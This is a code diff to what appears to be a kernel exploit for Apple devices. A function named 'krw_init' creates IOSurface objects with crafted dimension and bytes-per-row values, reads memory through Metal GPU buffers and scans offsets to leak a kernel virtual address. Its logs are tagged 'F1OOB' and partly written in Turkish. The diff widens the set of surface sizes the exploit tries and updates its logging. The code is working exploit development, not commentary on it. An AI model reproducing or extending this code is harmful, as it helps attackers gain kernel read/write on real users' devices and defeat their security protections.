@@ -156,20 +156,26 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-static NSString *build_bpr_xml_variant(int64_t bytesPerRow, int variantMode) {
+typedef struct {
+    int64_t width;
+    int64_t height;
+    int64_t bytesPerRow;
+} surface_variant_t;
+
+static NSString *build_surface_xml_variant(surface_variant_t v, int variantMode) {
     if (variantMode == 0) {
         return [NSString stringWithFormat:
                 @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
                 "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
                 "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
                 "<plist version=\"1.0\"><dict>"
-                "<key>IOSurfaceWidth</key><integer>64</integer>"
-                "<key>IOSurfaceHeight</key><integer>64</integer>"
+                "<key>IOSurfaceWidth</key><integer>%lld</integer>"
+                "<key>IOSurfaceHeight</key><integer>%lld</integer>"
                 "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
                 "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
                 "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
                 "</dict></plist>\n",
-                (long long)bytesPerRow];
+                (long long)v.width, (long long)v.height, (long long)v.bytesPerRow];
     }
 
     return normal_xml();
@@ -390,7 +396,6 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
 static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
 
-    /* Grup 1: 0x0..0x4000 | Grup 2: 0x3fff8..0x41000 | Grup 3: 0x50000..0x3ffff8 */
     int64_t windowDeltas[] = {
         0x0LL,
         0x8LL,
@@ -509,7 +514,11 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    int64_t bprCandidates[] = { 4096LL };
+    surface_variant_t variants[] = {
+        { 64,  64,  4096 },
+        { 128, 128, 8192 },
+        { 256, 256, 16384 }
+    };
     int activeVariantMode = 0;
 
     uint32_t chosenSid = 0;
@@ -522,22 +531,24 @@ int krw_init(void) {
     uint64_t foundKva = 0;
     int fallbackErr = KRW_ERR_F1_SURFACE;
 
-    for (size_t i = 0; i < sizeof(bprCandidates) / sizeof(bprCandidates[0]); i++) {
-        NSString *xml = build_bpr_xml_variant(bprCandidates[i], activeVariantMode);
+    for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
+        NSString *xml = build_surface_xml_variant(variants[i], activeVariantMode);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
         if (!sid) {
             fallbackErr = KRW_ERR_F1_SURFACE;
-            observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=0 vKr=0x%x",
-                         activeVariantMode, (long long)bprCandidates[i], vKr);
+            observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=0 vKr=0x%x",
+                         activeVariantMode, (long long)variants[i].width,
+                         (long long)variants[i].height, (long long)variants[i].bytesPerRow, vKr);
             continue;
         }
 
         IOSurfaceRef s = IOSurfaceLookup(sid);
         if (!s) {
             fallbackErr = KRW_ERR_LOOKUP;
-            observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=%u lookup başarısız",
-                         activeVariantMode, (long long)bprCandidates[i], sid);
+            observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u lookup başarısız",
+                         activeVariantMode, (long long)variants[i].width,
+                         (long long)variants[i].height, (long long)variants[i].bytesPerRow, sid);
             continue;
         }
 
@@ -558,8 +569,10 @@ int krw_init(void) {
             fallbackErr = KRW_ERR_AGX_MAP;
         }
 
-        observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
-                     activeVariantMode, (long long)bprCandidates[i], sid, vKr, alloc, ga, span, mapKr);
+        observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
+                     activeVariantMode, (long long)variants[i].width,
+                     (long long)variants[i].height, (long long)variants[i].bytesPerRow,
+                     sid, vKr, alloc, ga, span, mapKr);
 
         uint64_t cand = (mapKvaCand != 0) ? mapKvaCand : extract_kva_candidate(ga);
         if (cand != 0 && foundKva == 0) {
@@ -584,7 +597,7 @@ int krw_init(void) {
     }
 
     if (!chosenSid || !chosenSurf) {
-        observer_log(@"F1OOB bpr varyant yüzey oluşturulamadı.");
+        observer_log(@"F1OOB varyant yüzey oluşturulamadı.");
         return fallbackErr;
     }
 
